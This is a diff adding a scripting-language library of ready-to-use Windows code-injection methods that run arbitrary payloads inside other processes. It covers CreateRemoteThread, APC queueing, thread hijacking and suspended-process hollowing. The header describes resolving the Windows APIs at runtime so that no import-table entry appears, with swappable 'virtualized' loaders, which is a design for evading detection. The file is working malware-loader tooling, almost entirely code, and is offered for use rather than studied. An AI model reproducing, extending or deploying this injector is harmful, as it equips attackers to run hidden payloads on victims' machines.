@@ -1,0 +1,262 @@
+# inject - ready-to-use injection methods (namespace: inject, windows).
+#
+# All methods take the payload as (buf, off, len): a mem handle, the
+# payload offset inside it, and its length. Every method guards its FFI
+# calls with the ffi lib helpers, prints one step line per call, and
+# stores the remote RWX address in inject.raddr. Methods that create or
+# open a process/thread also set inject.pid / inject.tid.
+#
+# Payload contract (all methods): position-independent code, entry at
+# offset 0, no thread arguments.
+#
+#   inject.remote_thread(pid, buf, off, len)  classic CreateRemoteThread.
+#   inject.apc_queue(pid, tid, buf, off, len) QueueUserAPC on an existing
+#       thread: fires when that thread next enters an ALERTABLE wait
+#       (SleepEx/WaitForSingleObjectEx/...). A GUI message loop usually
+#       never goes alertable.
+#   inject.thread_hijack(pid, tid, buf, off, len)  suspend an existing
+#       thread, rewrite its RIP, resume: the payload REPLACES the
+#       thread's work (the original execution never resumes).
+#   inject.spawn(cmdline, buf, off, len)  CreateProcessW(CREATE_SUSPENDED)
+#       + write + RIP redirect + resume: the "process hollowing" shape
+#       minus the image unmap (nothing to unmap for a raw payload).
+#   inject.first_tid(pid)   first thread id of a process (Toolhelp32
+#       thread snapshot), 0 when none.
+#   inject.alloc_write(hproc, buf, off, len)  RWX alloc + payload write
+#       (the shared first half of every method above).
+#
+# The runner has no import-table entry for any of these APIs: they are
+# resolved at runtime by the VM FFI (a loader built on this lib is
+# "virtualized" - swapping technique means shipping a new .bc).
+
+#import ffi
+#import types
+
+lib("kernel32.dll")
+extern("void* OpenProcess(unsigned int access, int inherit, unsigned int pid)")
+extern("void* VirtualAllocEx(void* hproc, void* addr, unsigned long long size, unsigned int type, unsigned int prot)")
+extern("int WriteProcessMemory(void* hproc, void* dst, void* src, unsigned long long size, void* written)")
+extern("void* CreateRemoteThread(void* hproc, void* attr, unsigned long long stack, void* start, void* param, unsigned int flags, void* tid)")
+extern("void* OpenThread(unsigned int access, int inherit, unsigned int tid)")
+extern("unsigned int QueueUserAPC(void* pfn, void* hthread, unsigned long data)")
+extern("unsigned int SuspendThread(void* hthread)")
+extern("int GetThreadContext(void* hthread, void* ctx)")
+extern("int SetThreadContext(void* hthread, void* ctx)")
+extern("unsigned int ResumeThread(void* hthread)")
+extern("int CreateProcessW(void* app, void* cmd, void* pa, void* ta, int inherit, unsigned int flags, void* env, void* cwd, void* si, void* pi)")
+extern("void* CreateToolhelp32Snapshot(unsigned long flags, unsigned long pid)")
+# NB: ANSI Thread32First/Next on purpose: THREADENTRY32 has no string
+# field, and wine does not export the W variants (same pattern as
+# QueryServiceStatus in scm_exec).
+extern("int Thread32First(void* snap, void* entry)")
+extern("int Thread32Next(void* snap, void* entry)")
+extern("int TerminateProcess(void* hproc, unsigned int code)")
+extern("int CloseHandle(void* h)")
+
+PROCESS_ALL_ACCESS = 2097151     # 0x1F0FFF
+THREAD_ALL_ACCESS = 2032639     # 0x1F03FF
+MEM_COMMIT_RESERVE = 12288       # 0x3000 MEM_COMMIT | MEM_RESERVE
+PAGE_EXECUTE_READWRITE = 64      # 0x40
+CREATE_SUSPENDED = 4
+TH32CS_SNAPTHREAD = 4
+CONTEXT_CONTROL = 1048577       # 0x100001 CONTEXT_AMD64 | CONTEXT_CONTROL
+CTX_RIP = 248                    # CONTEXT x64: Rip offset (0xF8)
+CTX_FLAGS = 48                   # CONTEXT x64: ContextFlags offset (0x30)
+CTX_SIZE = 1232                  # sizeof(CONTEXT) x64 (0x4D0)
+SIW_SIZE = 104                    # sizeof(STARTUPINFOW) x64
+TE32_TID = 8                      # THREADENTRY32: th32ThreadID
+TE32_PID = 12                     # THREADENTRY32: th32OwnerProcessID
+PI_PID = 16                       # PROCESS_INFORMATION: dwProcessId
+PI_TID = 20                       # PROCESS_INFORMATION: dwThreadId
+
+raddr = 0
+pid = 0
+tid = 0
+
+
+def alloc_write(hproc, buf, off, len):
+    # RWX allocation + payload write in the target; returns the remote
+    # address (also stored in inject.raddr), or 0 on failure.
+    aw_raddr = VirtualAllocEx(hproc, 0, len, MEM_COMMIT_RESERVE, PAGE_EXECUTE_READWRITE)
+    if ffi.h(aw_raddr, "VirtualAllocEx") == 0:
+        return 0
+    print("[inject] VirtualAllocEx OK (remote addr " + str(aw_raddr) + ", RWX)")
+    aw_wok = WriteProcessMemory(hproc, aw_raddr, mem.ptr(buf) + off, len, 0)
+    if ffi.h(aw_wok, "WriteProcessMemory") == 0:
+        return 0
+    print("[inject] WriteProcessMemory OK (" + str(len) + " bytes)")
+    raddr = aw_raddr
+    return aw_raddr
+
+
+def remote_thread(tp_pid, buf, off, len):
+    # CreateRemoteThread injection; 1 on success. Sets inject.raddr.
+    tp_hproc = OpenProcess(PROCESS_ALL_ACCESS, 0, tp_pid)
+    if ffi.h(tp_hproc, "OpenProcess(pid " + str(tp_pid) + ")") == 0:
+        return 0
+    print("[inject] OpenProcess OK (pid " + str(tp_pid) + ", handle " + str(tp_hproc) + ")")
+    tp_raddr = alloc_write(tp_hproc, buf, off, len)
+    if tp_raddr == 0:
+        CloseHandle(tp_hproc)
+        return 0
+    tp_hthread = CreateRemoteThread(tp_hproc, 0, 0, tp_raddr, 0, 0, 0)
+    if ffi.h(tp_hthread, "CreateRemoteThread") == 0:
+        CloseHandle(tp_hproc)
+        return 0
+    print("[inject] CreateRemoteThread OK (thread handle " + str(tp_hthread) + ")")
+    CloseHandle(tp_hthread)
+    CloseHandle(tp_hproc)
+    return 1
+
+
+def first_tid(own_pid):
+    # first thread id of a process (Toolhelp32 thread snapshot); 0 if none
+    te_snap = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0)
+    if ffi.h(te_snap, "CreateToolhelp32Snapshot") == 0:
+        return 0
+    te_entry = mem.new(28)
+    mem.set_le(te_entry, 0, 4, 28)
+    te_r = Thread32First(te_snap, mem.ptr(te_entry))
+    te_tid = 0
+    while 1:
+        if istype(te_r, types.INT):
+            if te_r == 0:
+                break
+        else:
+            break
+        if mem.get_le(te_entry, TE32_PID, 4) == own_pid:
+            te_tid = mem.get_le(te_entry, TE32_TID, 4)
+            break
+        te_r = Thread32Next(te_snap, mem.ptr(te_entry))
+    CloseHandle(te_snap)
+    return te_tid
+
+
+def apc_queue(ap_pid, ap_tid, buf, off, len):
+    # QueueUserAPC injection on an existing thread; 1 on success.
+    # Fires when the thread next enters an alertable wait - see header.
+    ap_hproc = OpenProcess(PROCESS_ALL_ACCESS, 0, ap_pid)
+    if ffi.h(ap_hproc, "OpenProcess") == 0:
+        return 0
+    ap_raddr = alloc_write(ap_hproc, buf, off, len)
+    if ap_raddr == 0:
+        CloseHandle(ap_hproc)
+        return 0
+    CloseHandle(ap_hproc)
+    ap_hthread = OpenThread(THREAD_ALL_ACCESS, 0, ap_tid)
+    if ffi.h(ap_hthread, "OpenThread(tid " + str(ap_tid) + ")") == 0:
+        return 0
+    ap_r = QueueUserAPC(ap_raddr, ap_hthread, 0)
+    if ffi.h(ap_r, "QueueUserAPC") == 0:
+        CloseHandle(ap_hthread)
+        return 0
+    print("[inject] QueueUserAPC OK (tid " + str(ap_tid) + ") - fires on the next alertable wait")
+    CloseHandle(ap_hthread)
+    return 1
+
+
+def thread_hijack(hj_pid, hj_tid, buf, off, len):
+    # suspend / RIP rewrite / resume on an existing thread; 1 on success.
+    # The payload REPLACES the thread's work (original RIP is lost).
+    hj_hthread = OpenThread(THREAD_ALL_ACCESS, 0, hj_tid)
+    if ffi.h(hj_hthread, "OpenThread(tid " + str(hj_tid) + ")") == 0:
+        return 0
+    hj_susp = SuspendThread(hj_hthread)
+    if ffi.chk(hj_susp, "SuspendThread") == 0:
+        CloseHandle(hj_hthread)
+        return 0
+    hj_ctx = mem.new(CTX_SIZE + 16)
+    hj_raw = mem.ptr(hj_ctx)
+    hj_mod = hj_raw - 16 * (hj_raw / 16)
+    hj_al = hj_raw
+    if hj_mod != 0:
+        hj_al = hj_raw + 16 - hj_mod
+    hj_delta = hj_al - hj_raw
+    mem.set_le(hj_ctx, hj_delta + CTX_FLAGS, 4, CONTEXT_CONTROL)
+    hj_ok = GetThreadContext(hj_hthread, hj_al)
+    if ffi.h(hj_ok, "GetThreadContext") == 0:
+        ResumeThread(hj_hthread)
+        CloseHandle(hj_hthread)
+        return 0
+    print("[inject] thread suspended, context read (Rip=" + str(mem.get_le(hj_ctx, hj_delta + CTX_RIP, 8)) + ")")
+    hj_hproc = OpenProcess(PROCESS_ALL_ACCESS, 0, hj_pid)
+    if ffi.h(hj_hproc, "OpenProcess") == 0:
+        ResumeThread(hj_hthread)
+        CloseHandle(hj_hthread)
+        return 0
+    hj_raddr = alloc_write(hj_hproc, buf, off, len)
+    CloseHandle(hj_hproc)
+    if hj_raddr == 0:
+        ResumeThread(hj_hthread)
+        CloseHandle(hj_hthread)
+        return 0
+    mem.set_le(hj_ctx, hj_delta + CTX_RIP, 8, hj_raddr)
+    hj_ok = SetThreadContext(hj_hthread, hj_al)
+    if ffi.h(hj_ok, "SetThreadContext") == 0:
+        ResumeThread(hj_hthread)
+        CloseHandle(hj_hthread)
+        return 0
+    hj_r = ResumeThread(hj_hthread)
+    if ffi.chk(hj_r, "ResumeThread") == 0:
+        CloseHandle(hj_hthread)
+        return 0
+    print("[inject] thread hijacked: tid " + str(hj_tid) + " now runs the payload (Rip=" + str(hj_raddr) + ")")
+    CloseHandle(hj_hthread)
+    return 1
+
+
+def spawn(cmdline, buf, off, len):
+    # CreateProcessW(CREATE_SUSPENDED) + write + RIP redirect + resume.
+    # 1 on success. Sets inject.pid / inject.tid / inject.raddr.
+    sp_cmdbuf = mem.new(2048)
+    mem.write(sp_cmdbuf, 0, enc.utf16lez(cmdline))
+    sp_si = mem.new(SIW_SIZE + 16)
+    mem.set_le(sp_si, 0, 4, SIW_SIZE)
+    sp_pi = mem.new(24)
+    sp_ok = CreateProcessW(0, mem.ptr(sp_cmdbuf), 0, 0, 0, CREATE_SUSPENDED, 0, 0, mem.ptr(sp_si), mem.ptr(sp_pi))
+    if ffi.h(sp_ok, "CreateProcessW(" + cmdline + ", SUSPENDED)") == 0:
+        return 0
+    sp_pid = mem.get_le(sp_pi, PI_PID, 4)
+    sp_tid = mem.get_le(sp_pi, PI_TID, 4)
+    sp_hproc = mem.get_le(sp_pi, 0, 8)
+    sp_hthread = mem.get_le(sp_pi, 8, 8)
+    pid = sp_pid
+    tid = sp_tid
+    print("[inject] process created suspended (pid " + str(sp_pid) + ", tid " + str(sp_tid) + ")")
+    sp_ctx = mem.new(CTX_SIZE + 16)
+    sp_raw = mem.ptr(sp_ctx)
+    sp_mod = sp_raw - 16 * (sp_raw / 16)
+    sp_al = sp_raw
+    if sp_mod != 0:
+        sp_al = sp_raw + 16 - sp_mod
+    sp_delta = sp_al - sp_raw
+    mem.set_le(sp_ctx, sp_delta + CTX_FLAGS, 4, CONTEXT_CONTROL)
+    sp_ok = GetThreadContext(sp_hthread, sp_al)
+    if ffi.h(sp_ok, "GetThreadContext") == 0:
+        TerminateProcess(sp_hproc, 1)
+        CloseHandle(sp_hthread)
+        CloseHandle(sp_hproc)
+        return 0
+    sp_raddr = alloc_write(sp_hproc, buf, off, len)
+    if sp_raddr == 0:
+        TerminateProcess(sp_hproc, 1)
+        CloseHandle(sp_hthread)
+        CloseHandle(sp_hproc)
+        return 0
+    mem.set_le(sp_ctx, sp_delta + CTX_RIP, 8, sp_raddr)
+    sp_ok = SetThreadContext(sp_hthread, sp_al)
+    if ffi.h(sp_ok, "SetThreadContext") == 0:
+        TerminateProcess(sp_hproc, 1)
+        CloseHandle(sp_hthread)
+        CloseHandle(sp_hproc)
+        return 0
+    sp_r = ResumeThread(sp_hthread)
+    if ffi.chk(sp_r, "ResumeThread") == 0:
+        TerminateProcess(sp_hproc, 1)
+        CloseHandle(sp_hthread)
+        CloseHandle(sp_hproc)
+        return 0
+    print("[inject] process hollowed: " + cmdline + " (pid " + str(sp_pid) + ") resumes into the payload")
+    CloseHandle(sp_hthread)
+    CloseHandle(sp_hproc)
+    return 1
